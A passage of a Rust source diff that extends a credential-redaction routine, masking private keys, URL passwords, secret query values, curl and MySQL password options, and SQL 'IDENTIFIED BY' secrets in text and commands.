+    /// up to the next `-----END `, or the end of the key when there is none.
+    fn key_goes_on(&mut self, s: &str, from: usize, to: usize) {
+        let masked = &s[from..to];
+        charge(masked.len());
+        let begun = masked.rfind(KEY_BEGIN).map(|at| &masked[at..]);
+        if !begun.is_some_and(|key| key.contains("PRIVATE KEY") && !key.contains(KEY_END)) {
+            return;
+        }
+        let b = s.as_bytes();
+        let end = match self.key_end {
+            Some(end) if to <= end => end,
+            _ => find_str(&s[to..], KEY_END).map_or(usize::MAX, |n| to + n),
+        };
+        self.key_end = Some(end);
+        // Its last line is there. Without one, a header line or a line of a
+        // key must follow at once.
+        let label = b.get(end..).unwrap_or_default();
+        let label = &label[..label.len().min(KEY_END.len() + MAX_PEM_LABEL)];
+        if !label.windows(11).any(|w| w == b"PRIVATE KEY") {
+            let at = to + breaks_len(&b[to..]);
+            if header_name(&b[at..]) > 0 || starts_key_line(&b[at..]) {
+                self.key_until = usize::MAX;
+            }
+            return;
+        }
+        self.key_until = end;
+    }
+}
+
+/// `s` with `***` in place of each of `spans`, in order and apart, and where
+/// each `***` stands.
+fn masked_at(s: &str, spans: &[(usize, usize)]) -> (String, Vec<Written>) {
+    let mut out = String::with_capacity(s.len());
+    let mut masks = Vec::with_capacity(spans.len());
+    let mut copied = 0;
+    for &(from, to) in spans {
+        hide(&s[from..to]);
+        out.push_str(&s[copied..from]);
+        let at = out.len();
+        out.push_str(REDACTED);
+        copied = to;
+        masks.push(Written {
+            plain: (at, out.len()),
+            sent: (from, to),
+        });
+    }
+    out.push_str(&s[copied..]);
+    (out, masks)
+}
+
+/// One pass over `s`: the bytes of each credential shape.
+fn shape_spans(s: &str) -> Vec<(usize, usize)> {
     let b = s.as_bytes();
-    let mut out = String::new();
-    let (mut i, mut copied) = (0, 0);
+    let mut spans = Vec::new();
+    let mut i = 0;
     let mut dead = Dead::default();
     while i < b.len() {
         charge(0);
         // ASCII bytes are always char boundaries, so `&s[i..]` is safe.
+        let in_key = i < dead.key_until;
+        let s = if i < dead.read_again {
+            &s[..dead.next_key]
+        } else {
+            s
+        };
         let found = match b[i] {
-            b'"' | b'\'' => json_pair_at(&s[i..]),
-            b'\\' if b.get(i + 1) == Some(&b'"') => json_pair_at(&s[i..]),
+            b'"' | b'\'' => json_pair_at(&s[i..]).or_else(|| call_secret_at(s, i)),
+            b'\\' if b.get(i + 1) == Some(&b'"') => {
+                json_pair_at(&s[i..]).or_else(|| call_secret_at(s, i))
+            }
             b'<' => xml_element_at(&s[i..]),
+            // Whatever stands before it: a key may follow another at once.
+            b'-' if s[i..].starts_with(KEY_BEGIN) => pem_at(&s[i..]),
             // The letter of a written escape (`\\nPASSWORD=…`) is not the
             // first letter of the word after it, unless it is one
             // (`C:\\token=…`): both are read.
@@ -1270,20 +1719,38 @@ fn redact_shapes(s: &str) -> String {
             }
             _ => None,
         };
-        if let Some((len, keep)) = found {
-            out.push_str(&s[copied..i + keep]);
-            out.push_str(REDACTED);
-            i += len;
-            copied = i;
-        } else {
+        // A rule that hides nothing is no match: the scan always moves on.
+        let Some((len, keep)) = found.filter(|(len, keep)| len > keep) else {
             i += 1;
+            continue;
+        };
+        let from = i + keep;
+        if i < dead.read_again {
+            spans.push((from, i + len));
+            i += len;
+            continue;
+        }
+        let is_key = PRIVATE_KEYS.iter().any(|k| s[from..].starts_with(k))
+            || in_key && starts_key_line(&b[from..]);
+        spans.push((from, i + len));
+        dead.key_goes_on(s, from, i + len);
+        i += len;
+        if is_key && b.get(i).is_some_and(|c| !c.is_ascii_whitespace()) {
+            // The last word of a key may be the start of something longer that
+            // another rule reads (`eyJ….eyJ…`, `…/db_password=x`): once, that
+            // word is read again by them, and what they hide is added.
+            let word = b[from..i].iter().rev().take_while(|&&c| is_base64(c));
+            let word = word.count();
+            charge(word);
+            dead.read_again = i;
+            if dead.next_key < i {
+                let next = find_str(&s[i..], KEY_BEGIN.trim_end());
+                dead.next_key = next.map_or(s.len(), |n| i + n);
+            }
+            i -= word;
         }
     }
-    if copied == 0 {
-        return s.to_string();
-    }
-    out.push_str(&s[copied..]);
-    out
+    joined(spans, false)
 }
 
 /// `b[i]` follows an escape written out: `\\n`, `\\r` or `\\t`.
@@ -1318,38 +1785,28 @@ fn find_str(h: &str, needle: &str) -> Option<usize> {
 /// `scheme://user:pass@host` → `scheme://user:***@host`; a long user with
 /// no password (a token used as user) → `scheme://***@host`. A password
 /// holding `/`, `?` or `#` ends at the first `@` followed by a host.
-fn redact_url_userinfo(s: &str) -> String {
-    let mut out = String::with_capacity(s.len());
-    let mut rest = s;
-    while let Some(i) = find_str(rest, "://") {
-        let (head, tail) = rest.split_at(i + 3);
-        out.push_str(head);
+fn userinfo_spans(s: &str) -> Vec<(usize, usize)> {
+    let mut spans = Vec::new();
+    let mut from = 0;
+    while let Some(i) = find_str(&s[from..], "://") {
+        from += i + 3;
+        let tail = &s[from..];
         let authority_end = find_char(tail, ends_url_part).unwrap_or(tail.len());
-        let authority = &tail[..authority_end];
-        let at = authority
+        let at = tail[..authority_end]
             .rfind('@')
             .or_else(|| wide_userinfo_end(tail, authority_end));
-        match at {
-            Some(at) => {
-                let userinfo = &tail[..at];
-                match userinfo.find(':') {
-                    Some(colon) if colon + 1 < userinfo.len() => {
-                        out.push_str(&userinfo[..=colon]);
-                        out.push_str(REDACTED);
-                    }
-                    None if userinfo.len() >= 16 => out.push_str(REDACTED),
-                    _ => out.push_str(userinfo),
-                }
-                rest = &tail[at..];
-            }
-            None => {
-                out.push_str(authority);
-                rest = &tail[authority_end..];
-            }
+        let Some(at) = at else {
+            from += authority_end;
+            continue;
+        };
+        match tail[..at].find(':') {
+            Some(colon) if colon + 1 < at => spans.push((from + colon + 1, from + at)),
+            None if at >= 16 => spans.push((from, from + at)),
+            _ => {}
         }
+        from += at;
     }
-    out.push_str(rest);
-    out
+    spans
 }
 
 /// The `@` ending a `user:password` whose password holds `/`, `?` or `#`:
@@ -1387,31 +1844,29 @@ fn wide_userinfo_end(tail: &str, authority_end: usize) -> Option<usize> {
 }
 
 /// `?token=…`, `&password=…`, `&sig=…`: the value becomes `***`.
-fn redact_query_values(s: &str) -> String {
-    let mut out = String::with_capacity(s.len());
-    let mut rest = s;
-    while let Some(i) = find_char(rest, |c| c == '?' || c == '&') {
-        let (head, tail) = rest.split_at(i + 1);
-        out.push_str(head);
+fn query_spans(s: &str) -> Vec<(usize, usize)> {
+    let mut spans = Vec::new();
+    let mut from = 0;
+    while let Some(i) = find_char(&s[from..], |c| c == '?' || c == '&') {
+        from += i + 1;
+        let tail = &s[from..];
         let name_end = find_char(tail, |c: char| c == '=' || c == '&' || ends_url_part(c))
             .unwrap_or(tail.len());
-        if tail[name_end..].starts_with('=') && query_name_is_sensitive(&tail[..name_end]) {
-            let value = &tail[name_end + 1..];
-            let value_end = find_char(value, |c: char| {
-                c == '&' || c == '#' || ends_url_part(c) && c != '/'
-            })
-            .unwrap_or(value.len());
-            out.push_str(&tail[..=name_end]);
-            if value_end > 0 {
-                out.push_str(REDACTED);
-            }
-            rest = &value[value_end..];
-        } else {
-            rest = tail;
+        if !tail[name_end..].starts_with('=') || !query_name_is_sensitive(&tail[..name_end]) {
+            continue;
         }
+        from += name_end + 1;
+        let value = &s[from..];
+        let len = find_char(value, |c: char| {
+            c == '&' || c == '#' || ends_url_part(c) && c != '/'
+        })
+        .unwrap_or(value.len());
+        if len > 0 {
+            spans.push((from, from + len));
+        }
+        from += len;
     }
-    out.push_str(rest);
-    out
+    spans
 }
 
 /// Standard base64, padded or not (clients send both).
@@ -1507,8 +1962,64 @@ const MYSQL_CLIENTS: &[&str] = &[
     "mariadb-admin",
 ];
 
+/// `program` is one of [`MYSQL_CLIENTS`], with its folder or without.
+pub(crate) fn is_client(program: &str) -> bool {
+    let name = program.rsplit(['/', '\\']).next();
+    name.is_some_and(|n| MYSQL_CLIENTS.contains(&n))
+}
+
+/// The item of a list of arguments that starts with `-p`, after a database
+/// client: the password goes, the option stays.
+fn client_password(item: &str) -> Option<String> {
+    let password = item.strip_prefix("-p").filter(|p| !p.is_empty())?;
+    hide(password);
+    HIDES_WORD.set(true);
+    Some(format!("-p{REDACTED}"))
+}
+
+/// The key of the half of a pair that names the other.
+pub(crate) fn names_pair(key: &str) -> bool {
+    PAIR_NAME_FIELDS.contains(&normalize_key(key).as_str())
+}
+
+/// `name` is that of a secret.
+pub(crate) fn names_secret(name: &str) -> bool {
+    key_is_sensitive(name)
+}
+
+/// `n` bytes were read by a rule of another module.
+pub(crate) fn spend(n: usize) {
+    charge(n);
+}
+
 /// Options whose value is `user:password` (`curl -u`, `--user`).
-const USER_PASSWORD_FLAGS: &[&str] = &["--proxy-user", "--user", "-u"];
+const USER_PASSWORD_FLAGS: &[&str] = &["--proxy-user", "--user"];
+/// Short options of curl that take no value: they may stand before its `u`
+/// in one group (`-sku user:password`), at most [`MAX_FLAG_GROUP`] of them.
+const FLAGS_BEFORE_U: &[u8] = b"0123456#GILNORSfgijklnqsv";
+const MAX_FLAG_GROUP: usize = 8;
+
+/// Length of the option of [`user_password_at`] at the start of `t`, or 0.
+fn user_flag_len(t: &str) -> usize {
+    if let Some(flag) = USER_PASSWORD_FLAGS.iter().find(|f| t.starts_with(**f)) {
+        return flag.len();
+    }
+    let Some(group) = t.strip_prefix('-') else {
+        return 0;
+    };
+    let head = &group.as_bytes()[..group.len().min(MAX_FLAG_GROUP)];
+    let n = run_len(head, |c| FLAGS_BEFORE_U.contains(&c));
+    if group.as_bytes().get(n) == Some(&b'u') {
+        n + 2
+    } else {
+        0
+    }
+}
+
+/// `rsync -vu host:/path`: after a group of options, `:/` starts a path.
+fn is_remote_path(flag: &str, password: &[u8]) -> bool {
+    flag.len() > 2 && !flag.starts_with("--") && password.first() == Some(&b'/')
+}
 
 /// Auth schemes that may hold digits or dashes; under an
 /// `…authorization` name any other one-word scheme of letters counts too.
@@ -1590,7 +2101,7 @@ fn blanks(b: &[u8]) -> usize {
 /// Length of the value starting `rest`: a quoted value to its closing
 /// quote (see [`quoted_len`]), else up to a byte of [`ends_value`] or a
 /// command substitution. 0 when it holds no secret.
-fn value_len(rest: &str) -> usize {
+pub(crate) fn value_len(rest: &str) -> usize {
     match rest.as_bytes().first() {
         Some(&q @ (b'\'' | b'"')) => {
             let body = &rest[1..];
@@ -1601,6 +2112,8 @@ fn value_len(rest: &str) -> usize {
                 n => n + 1,
             }
         }
+        // A private key goes whole, not its first word.
+        _ if let Some((key, _)) = pem_at(rest) => key,
         _ => {
             // Up to the first of the two: a whole word read for a `$(` at
             // its start would be read again from there.
@@ -1745,8 +2258,9 @@ fn scheme_len(name: &str, v: &[u8]) -> Option<usize> {
 /// name and separator kept))`, or `Err(length of the name run)` when it
 /// fails, a failure that holds for every start inside that name. After an
 /// auth scheme (`Authorization: Token …`) the scheme stays and the
-/// credential goes ([`credential_len`]).
-fn assignment_at(t: &str) -> Result<(usize, usize), usize> {
+/// credential goes ([`credential_len`]). `configured`: `configure set` stands
+/// before the name (`aws configure set aws_secret_access_key …`).
+fn assignment_at(t: &str, configured: bool) -> Result<(usize, usize), usize> {
     let b = t.as_bytes();
     let name = run_len(b, is_name_byte);
     let fail = Err(name.max(1));
@@ -1796,6 +2310,8 @@ fn assignment_at(t: &str) -> Result<(usize, usize), usize> {
         {
             j
         }
+        // `aws configure set NAME value`.
+        Some(_) if before > 0 && configured => j,
         // `PASSWORD 'value'` (SQL): a quoted value right after the name.
         Some(b'\'') if before > 0 => j,
         _ => return fail,
@@ -1803,8 +2319,20 @@ fn assignment_at(t: &str) -> Result<(usize, usize), usize> {
     if !key_is_sensitive(&t[..name]) {
         return fail;
     }
+    // `password = b"…"`, `PASSWORD = N'…'` (SQL), `PASSWORD=$'…'` (a shell):
+    // the quoted text is the value. With no blank, a letter may be the value
+    // itself (`"PASSWORD=b"`).
+    let glued = !b[value_at - 1].is_ascii_whitespace();
+    let prefix = literal_prefix(&b[value_at..]);
+    let shell = b[value_at..].starts_with(b"$'") || b[value_at..].starts_with(b"N'");
+    let value_at = value_at + if glued && !shell { 0 } else { prefix };
     let rest = &t[value_at..];
-    // A private key goes whole, not its first word.
+    // `auth=("bob", "…")`, `auth=HTTPBasicAuth("bob", "…")` (Python),
+    // `password: str = "…"`.
+    if let Some((end, at)) = called_value_at(rest).or_else(|| typed_value_at(rest)) {
+        return Ok((value_at + end, value_at + at));
+    }
+    // A private key goes whole, whatever the name.
     if let Some((len, _)) = pem_at(rest) {
         return Ok((value_at + len, value_at));
     }
@@ -1837,7 +2365,7 @@ fn assignment_at(t: &str) -> Result<(usize, usize), usize> {
 /// Length of the header of a YAML block (` |`, ` >-`, up to the indented
 /// line that follows), or 0. The secret is the first word of that line: a
 /// mask that took the lines after it could hide commands.
-fn yaml_block(b: &[u8]) -> usize {
+pub(crate) fn yaml_block(b: &[u8]) -> usize {
     let mut j = blanks(b);
     if !matches!(b.get(j), Some(b'|' | b'>')) {
         return 0;
@@ -1856,7 +2384,8 @@ fn yaml_block(b: &[u8]) -> usize {
 }
 
 /// `IDENTIFIED BY 'value'` (SQL), quoted or not, with or without its
-/// `PASSWORD` or `VALUES` word: `(length, bytes kept)`.
+/// `PASSWORD` or `VALUES` word, or `IDENTIFIED WITH plugin BY 'value'` (or
+/// `AS 'hash'`, MySQL 8): `(length, bytes kept)`.
 fn identified_by_at(t: &str) -> Option<(usize, usize)> {
     let b = t.as_bytes();
     let word = |at: usize, w: &str| {
@@ -1867,7 +2396,14 @@ fn identified_by_at(t: &str) -> Option<(usize, usize)> {
         let gap = b.get(end..).map_or(0, blanks);
         (found && gap > 0).then_some(end + gap)
     };
-    let by = word(word(0, "identified")?, "by")?;
+    let mut from = word(0, "identified")?;
+    let with = word(from, "with");
+    if let Some(at) = with {
+        let head = &b[at..b.len().min(at + MAX_TEXT_KEY)];
+        let plugin = run_len(head, |c| is_name_byte(c) || b"\"'`".contains(&c));
+        from = at + plugin + blanks(&b[at + plugin..]);
+    }
+    let by = word(from, "by").or_else(|| with.and_then(|_| word(from, "as")))?;
     let at = word(by, "password")
         .or_else(|| word(by, "values"))
         .unwrap_or(by);
@@ -1919,6 +2455,11 @@ fn json_string_end(b: &[u8], q: Quote) -> usize {
 /// block is data: a call or a command in it, outside its strings, ends it
 /// and stays readable.
 fn json_block_end(b: &[u8], q: Quote) -> usize {
+    json_block(b, q).0
+}
+
+/// [`json_block_end`], and how many of its blocks are still open there.
+fn json_block(b: &[u8], q: Quote) -> (usize, usize) {
     let mut depth = 0usize;
     let mut j = 0;
     while j < b.len() {
@@ -1928,7 +2469,7 @@ fn json_block_end(b: &[u8], q: Quote) -> usize {
                 depth = depth.saturating_sub(1);
                 if depth == 0 {
                     charge(j);
-                    return j + 1;
+                    return (j + 1, 0);
                 }
             }
             b'"' if q != Quote::Escaped => {
@@ -1939,14 +2480,14 @@ fn json_block_end(b: &[u8], q: Quote) -> usize {
             }
             b'(' | b'`' | b'$' | b';' | b'|' | b'&' => {
                 charge(j);
-                return j;
+                return (j, depth);
             }
             _ => {}
         }
         j += 1;
     }
     charge(b.len());
-    b.len()
+    (b.len(), depth)
 }
 
 /// A `"key": value` pair of JSON quoted inside a text (`Response:
@@ -1980,8 +2521,11 @@ fn json_pair_at(t: &str) -> Option<(usize, usize)> {
     if b.get(j) == Some(&b',') && key.starts_with('-') {
         return quoted_argument_at(t, key, j + 1, quote);
     }
-    if b.get(j) != Some(&b':') || !key_is_sensitive(key) {
+    if !key_is_sensitive(key) {
         return None;
+    }
+    if b.get(j) != Some(&b':') {
+        return code_value_at(t, j);
     }
     j += 1;
     j += run_len(&b[j..], |c| c.is_ascii_whitespace());
@@ -1993,12 +2537,129 @@ fn json_pair_at(t: &str) -> Option<(usize, usize)> {
     }
     let len = match v.first()? {
         b'{' | b'[' => json_block_end(v, quote),
+        _ if let Some((key, _)) = pem_at(&t[j..]) => key,
         _ => run_len(v, |c| {
             !(c.is_ascii_whitespace() || b",}]\"'\\".contains(&c))
         }),
     };
     let count = v[..len].iter().all(u8::is_ascii_digit) && is_count_name(key);
     (len > 0 && !count).then_some((j + len, j))
+}
+
+/// After a sensitive name in quotes, at `t[j..]`: `=> 'value'` (PHP, Ruby,
+/// Perl) or `] = 'value'` (`config["password"] = …`). Only a quoted value: any
+/// other is code, which the approver reads.
+fn code_value_at(t: &str, mut j: usize) -> Option<(usize, usize)> {
+    let b = t.as_bytes();
+    if b[j..].starts_with(b"=>") {
+        j += 2;
+    } else {
+        if b.get(j) != Some(&b']') {
+            return None;
+        }
+        j += 1;
+        j += blanks(&b[j..]);
+        if b.get(j) != Some(&b'=') {
+            return None;
+        }
+        j += 1;
+    }
+    j += run_len(&b[j..], |c| c.is_ascii_whitespace());
+    quoted_literal_at(t, j)
+}
+
+/// The text between the quotes that open `t[j..]`: `(its end, its start)`.
+fn quoted_literal_at(t: &str, mut j: usize) -> Option<(usize, usize)> {
+    j += literal_prefix(&t.as_bytes()[j..]);
+    let v = &t.as_bytes()[j..];
+    let quote = [Quote::Double, Quote::Escaped, Quote::Single]
+        .into_iter()
+        .find(|q| v.starts_with(q.mark()))?;
+    let start = j + quote.mark().len();
+    let end = start + quoted_len(&t[start..], json_string_end(&t.as_bytes()[start..], quote));
+    (end > start).then_some((end, start))
+}
+
+/// The second item of `"first", "second"`, `t[j..]` starting at the first
+/// one, when `first` is accepted: `(its end, its start)`.
+fn second_literal_at(t: &str, j: usize, accept: impl Fn(&str) -> bool) -> Option<(usize, usize)> {
+    let b = t.as_bytes();
+    let gap = |j: usize| j + run_len(&b[j..], |c| c.is_ascii_whitespace());
+    let quote = [Quote::Double, Quote::Escaped, Quote::Single]
+        .into_iter()
+        .find(|q| b[j..].starts_with(q.mark()))?;
+    let at = j + quote.mark().len();
+    let head = &b[at..b.len().min(at + MAX_TEXT_KEY)];
+    let first = run_len(head, |c| !ends_line(c) && !b"\"'\\".contains(&c));
+    let end = at + first;
+    if !b[end..].starts_with(quote.mark()) || !accept(t.get(at..end)?) {
+        return None;
+    }
+    let comma = gap(end + quote.mark().len());
+    if b.get(comma) != Some(&b',') {
+        return None;
+    }
+    quoted_literal_at(t, gap(comma + 1))
+}
+
+/// Most blanks between the parenthesis of a call and its first argument.
+const MAX_CALL_GAP: usize = 8;
+
+/// A call that names a secret, then gives it: `define('DB_PASSWORD', '…')`,
+/// `getenv("DB_PASSWORD", "…")`, `setRequestHeader("X-Api-Key", "…")`, or
+/// `HTTPBasicAuth('bob', '…')`. `i` is the quote of its first argument.
+fn call_secret_at(s: &str, i: usize) -> Option<(usize, usize)> {
+    let before = &s.as_bytes()[..i];
+    let gap = before.iter().rev().take(MAX_CALL_GAP);
+    let gap = gap.take_while(|c| c.is_ascii_whitespace()).count();
+    let call = before[..i - gap].strip_suffix(b"(")?;
+    let login = call.ends_with(b"HTTPBasicAuth");
+    second_literal_at(&s[i..], 0, |first| login || key_is_sensitive(first))
+}
+
+/// `t` is a call whose first argument is quoted and that hides its second
+/// one: up to that second one, `(its end, its start)`.
+fn called_value_at(t: &str) -> Option<(usize, usize)> {
+    let b = t.as_bytes();
+    let name = run_len(&b[..b.len().min(MAX_TEXT_KEY)], |c| {
+        is_name_byte(c) || c == b':'
+    });
+    if b.get(name) != Some(&b'(') {
+        return None;
+    }
+    let first = name + 1 + run_len(&b[name + 1..], |c| c.is_ascii_whitespace());
+    if name == 0 {
+        return second_literal_at(t, first, |_| true);
+    }
+    let first = first.min(name + 1 + MAX_CALL_GAP);
+    call_secret_at(t, first).map(|(end, at)| (first + end, first + at))
+}
+
+/// Length of what may stand before the quote of a literal (`b"…"`, `N'…'`,
+/// `$'…'`, `@"…"`), or 0.
+fn literal_prefix(b: &[u8]) -> usize {
+    let head = &b[..b.len().min(3)];
+    let n = run_len(head, |c| b"bBrRuUfFN@$".contains(&c));
+    match b.get(n) {
+        Some(b'"' | b'\'') if n < 3 => n,
+        _ => 0,
+    }
+}
+
+/// Types written between a name and its value (`password: str = "…"`).
+const TEXT_TYPES: [&str; 5] = ["&'static str", "&str", "string", "String", "str"];
+
+/// The value after such a type, `t` starting at it.
+fn typed_value_at(t: &str) -> Option<(usize, usize)> {
+    let b = t.as_bytes();
+    let kind = TEXT_TYPES.iter().find(|k| t.starts_with(**k))?;
+    let mut at = kind.len();
+    at += blanks(&b[at..]);
+    if b.get(at) != Some(&b'=') {
+        return None;
+    }
+    at += 1;
+    quoted_literal_at(t, at + blanks(&b[at..]))
 }
 
 /// The quote opening `v`. A Python literal may quote its value either way.
@@ -2059,14 +2720,16 @@ fn xml_element_at(t: &str) -> Option<(usize, usize)> {
 }
 
 /// `-u user:password`, `-uuser:password`, `--user user:password` or
-/// `--user=user:password` (curl, wget): the password goes. `Err(bytes
-/// read)` when it fails, a failure that holds for every start inside them.
-fn user_password_at(t: &str) -> Result<(usize, usize), usize> {
+/// `--user=user:password` (curl, wget), quoted or not: the password goes,
+/// its quotes stay. `opener`: the quote just before the option, which the
+/// same quote right after it closes (`'-u', …`). `Err(bytes read)` when it fails, a failure that holds for every start inside them.
+fn user_password_at(t: &str, opener: Option<u8>) -> Result<(usize, usize), usize> {
     let b = t.as_bytes();
-    let Some(flag) = USER_PASSWORD_FLAGS.iter().find(|f| t.starts_with(**f)) else {
+    let mut j = user_flag_len(t);
+    if j == 0 {
         return Err(1);
-    };
-    let mut j = flag.len();
+    }
+    let flag = &t[..j];
     let gap = blanks(&b[j..]);
     if flag.starts_with("--") {
         // A long option ends at `=` or a blank (`--username` is not one).
@@ -2078,21 +2741,107 @@ fn user_password_at(t: &str) -> Result<(usize, usize), usize> {
     } else {
         j += gap;
     }
+    if gap == 0 && opener.is_some() && b.get(j).copied() == opener {
+        return Err(j);
+    }
+    if let Some(&mark @ (b'\'' | b'"')) = b.get(j) {
+        return quoted_user_password_at(b, j + 1, mark)
+            .and_then(|(end, at)| found(b, flag, end, at));
+    }
     let user = run_len(&b[j..], |c| !ends_value(c) && c != b':');
     j += user;
     if user == 0 || b.get(j) != Some(&b':') {
         return Err(j.max(1));
     }
     j += 1;
+    // `bob:'…'`: only the password is quoted.
+    if let Some(&mark @ (b'\'' | b'"')) = b.get(j) {
+        j += 1;
+        let password = quoted_run(&b[j..], |c| c == mark);
+        // `a:"password":…`: a name, and its value comes after it.
+        return if password == 0 || b[j + password..].starts_with(&[mark, b':']) {
+            Err(j)
+        } else {
+            found(b, flag, j + password, j)
+        };
+    }
     let password = run_len(&b[j..], |c| !ends_value(c));
     if password == 0 {
         return Err(j);
     }
-    Ok((j + password, j))
+    found(b, flag, j + password, j)
+}
+
+/// `b[at..end]` is the password of `flag`, unless a path starts there.
+fn found(b: &[u8], flag: &str, end: usize, at: usize) -> Result<(usize, usize), usize> {
+    if is_remote_path(flag, &b[at..end]) {
+        Err(at)
+    } else {
+        Ok((end, at))
+    }
+}
+
+/// [`user_password_at`] for `'user:password'`, `b[start..]` being the text
+/// after its quote. The user may hold a blank or the other quote. A user
+/// that starts with `+` is a date format (`date -u '+%H:%M'`).
+fn quoted_user_password_at(b: &[u8], start: usize, mark: u8) -> Result<(usize, usize), usize> {
+    let user = quoted_run(&b[start..], |c| c == mark || c == b':');
+    let colon = start + user;
+    if user > 0 && b.get(colon) == Some(&b':') && b[start] != b'+' {
+        let password = quoted_run(&b[colon + 1..], |c| c == mark);
+        if password > 0 {
+            return Ok((colon + 1 + password, colon + 1));
+        }
+    }
+    // It says nothing of an option after its quote. Two of these readings
+    // share no byte unless their quotes differ: the work stays linear.
+    Err(start)
+}
+
+/// Length of a quoted text that `ends` closes, with the other bounds of
+/// [`quoted_len`]: a line break, a backquote, a command substitution.
+fn quoted_run(b: &[u8], ends: impl Fn(u8) -> bool) -> usize {
+    let len = (0..b.len())
+        .find(|&k| ends(b[k]) || ends_line(b[k]) || b[k] == b'`' || starts_substitution(&b[k..]))
+        .unwrap_or(b.len());
+    charge(len);
+    len
 }
 
 /// `-----BEGIN` in base64, up to the last letter its next byte leaves alone.
 const BASE64_PEM_START: &str = "LS0tLS1CRUdJTi";
+
+/// The start of the first and of the last line of a private key.
+const KEY_BEGIN: &str = "-----BEGIN ";
+const KEY_END: &str = "-----END ";
+/// How a key starts: in PEM, then in a PuTTY file ([`putty_at`]).
+const PRIVATE_KEYS: [&str; 3] = [KEY_BEGIN, "PuTTY-User-Key-File-", "Private-Lines: "];
+
+/// Most blanks before a line of a key that has no `-----END`.
+const MAX_KEY_INDENT: usize = 64;
+
+/// Most digits of a line number before a line of a key.
+const MAX_LINE_NUMBER: usize = 8;
+
+/// Length of the name when `b` starts with `Name: `, else 0.
+fn header_name(b: &[u8]) -> usize {
+    let name = run_len(b, |c| c.is_ascii_alphanumeric() || c == b'-');
+    if b[name..].starts_with(b": ") {
+        name
+    } else {
+        0
+    }
+}
+
+/// `b` starts with a word long enough to be a line of a key.
+fn starts_key_line(b: &[u8]) -> bool {
+    let first = &b[..b.len().min(MIN_KEY_WORD)];
+    run_len(first, is_base64) == MIN_KEY_WORD
+}
+
+fn is_base64(c: u8) -> bool {
+    c.is_ascii_alphanumeric() || b"+/=".contains(&c)
+}
 
 /// Shortest word of a key's body that needs no `-----END` after it: a
 /// shorter one in the middle may be a command.
@@ -2118,10 +2867,17 @@ fn breaks_len(b: &[u8]) -> usize {
     n
 }
 
+/// Longest part of a header line read without a word of a key: past it the
+/// line is taken for an odd one. Each of its long words starts a reading: with
+/// no limit, each would read the whole line.
+const MAX_KEY_HEADER: usize = 1024;
+
 /// Length of a private key's body, `t` starting right after its first
 /// line: base64 words and `Name: value` lines, up to `end` (kept out). A
 /// line that belongs to no key ends it, so that nothing hides behind a
-/// key that never ends: only the last word may be short.
+/// key that never ends: only the last word may be short. A header line with
+/// an odd character (`Comment: Alice <alice@…>`) is such a line, and stays
+/// readable; the key after it is still masked ([`key_line_at`]).
 fn key_body_len(t: &str, end: &str) -> usize {
     let b = t.as_bytes();
     let (mut n, mut kept) = (0, 0);
@@ -2133,13 +2889,42 @@ fn key_body_len(t: &str, end: &str) -> usize {
         let word = run_len(&b[n..], |c| {
             c.is_ascii_alphanumeric() || b"+/=".contains(&c)
         });
-        let name = run_len(&b[n..], |c| c.is_ascii_alphanumeric() || c == b'-');
-        if name > 0 && b[n + name..].starts_with(b": ") {
-            // `DEK-Info: AES-128-CBC,…`, `Comment: rsa-key-20200101`.
-            let line = run_len(&b[n + name..], |c| {
-                c.is_ascii_alphanumeric() || b" :,./()_@+=-".contains(&c)
-            });
-            n += name + line;
+        let name = header_name(&b[n..]);
+        if name > 0 {
+            // The rule of a sensitive name reads its value better.
+            let named = key_is_sensitive(&t[n..n + name]);
+            // `DEK-Info: AES-128-CBC,…`, `Comment: rsa-key-20200101`. The
+            // key may be written on the same line: when an odd character ends
+            // that line, what was read is masked up to its last word of a key
+            // or its last start of one, which reads the rest: no byte is read
+            // again from each of them.
+            let mut at = n + name;
+            while b
+                .get(at)
+                .is_some_and(|c| c.is_ascii_alphanumeric() || b" :,./()_@+=-".contains(c))
+            {
+                charge(0);
+                if b[at] == b'-' && t[at..].starts_with(end) {
+                    return at;
+                }
+                if b[at] == b'-' && t[at..].starts_with(KEY_BEGIN) {
+                    kept = at;
+                }
+                if at.saturating_sub(kept.max(n)) > MAX_KEY_HEADER {
+                    return kept;
+                }
+                if b[at - 1] == b' ' && !named {
+                    // `password=…` is no line of a key: its own rule reads it.
+                    let word = run_len(&b[at..], |c| {
+                        c.is_ascii_alphanumeric() || b"+/".contains(&c)
+                    });
+                    if word >= MIN_KEY_WORD {
+                        kept = at + word;
+                    }
+                }
+                at += 1;
+            }
+            n = at;
             if n < b.len() && break_len(&b[n..]) == 0 {
                 return kept;
             }
@@ -2166,12 +2951,70 @@ fn key_body_len(t: &str, end: &str) -> usize {
     }
 }
 
+/// `before` ends with a line break, then at most [`MAX_KEY_INDENT`] blanks.
+fn starts_line_after_blanks(before: &[u8]) -> bool {
+    let blanks = before
+        .iter()
+        .rev()
+        .take(MAX_KEY_INDENT)
+        .take_while(|&&c| c == b' ' || c == b'\t')
+        .count();
+    charge(blanks);
+    let line = &before[..before.len() - blanks];
+    matches!(line, [.., b'\n' | b'\r'] | [.., b'\\', b'n' | b'r'])
+}
+
+/// The key itself, after a header line left readable: from its first line,
+/// up to its `-----END`, or the first line that belongs to no key when it
+/// has none. Never a word in the middle of a line then: it may be a command's.
+/// With its `-----END`, each line may follow what a tool or a source file puts
+/// before it: `-` (a diff), `2:` or `2→` (numbered lines), a quote.
+fn key_line_at(s: &str, i: usize, dead: &mut Dead) -> Option<(usize, usize)> {
+    let b = s.as_bytes();
+    let closed = dead.key_until != usize::MAX;
+    // `-MIIE…` or `2-MIIE…`: `-` is a byte of a name, and the word starts
+    // before it. At the start of a line only: a run of such marks would be read
+    // to its end from each of them.
+    let before = &b[..i];
+    if closed
+        && (before.last().is_none_or(u8::is_ascii_whitespace) || after_escape(b, i))
+        && let head = &b[i..b.len().min(i + MAX_LINE_NUMBER)]
+        && let from = i + run_len(head, |c| c.is_ascii_digit()) + 1
+        && b.get(from - 1) == Some(&b'-')
+        && starts_key_line(&b[from..])
+    {
+        let body = key_body_len(&s[from..], KEY_END);
+        return (body > 0).then_some((from - i + body, from - i));
+    }
+    // First: a run of blanks would be read back from each of them.
+    if !starts_key_line(&b[i..]) {
+        return None;
+    }
+    let starts_line = match b.get(i.checked_sub(1)?)? {
+        b'\n' | b'\r' => true,
+        b'n' | b'r' => after_escape(b, i),
+        // Its lines may be set in from the margin.
+        b' ' | b'\t' => closed || starts_line_after_blanks(&b[..i]),
+        &c => closed && !is_name_byte(c) && !is_base64(c),
+    };
+    if !starts_line {
+        return None;
+    }
+    // A long word that names an odd header (`AAAA…: %`) is no line of the
